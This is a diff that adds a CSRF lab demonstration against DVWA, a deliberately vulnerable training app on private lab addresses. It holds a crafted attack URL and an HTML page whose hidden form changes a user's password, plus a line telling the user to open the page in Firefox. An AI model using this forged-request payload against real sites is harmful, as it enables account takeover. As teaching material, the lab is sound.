@@ -1,0 +1,19 @@
+http://192.168.1.10/dvwa/vulnerabilities/csrf/?password_new=dvs11&password_conf=dvs11&password_conf=dvs22&change=change#
+<!DOCTYPE html>
+<html>
+<body>
+<h2>CSRF Lab Demonstration</h2>
+
+<form action="http://192.168.56.101/dvwa/vulnerabilities/csrf/"
+      method="GET">
+
+  <input type="hidden" name="password_new" value="LabTest456">
+  <input type="hidden" name="password_conf" value="LabTest456">
+  <input type="hidden" name="Change" value="Change">
+
+  <input type="submit" value="Submit">
+</form>
+
+</body>
+</html>
+Open the saved file csrf_demo.html using Mozilla Firefox
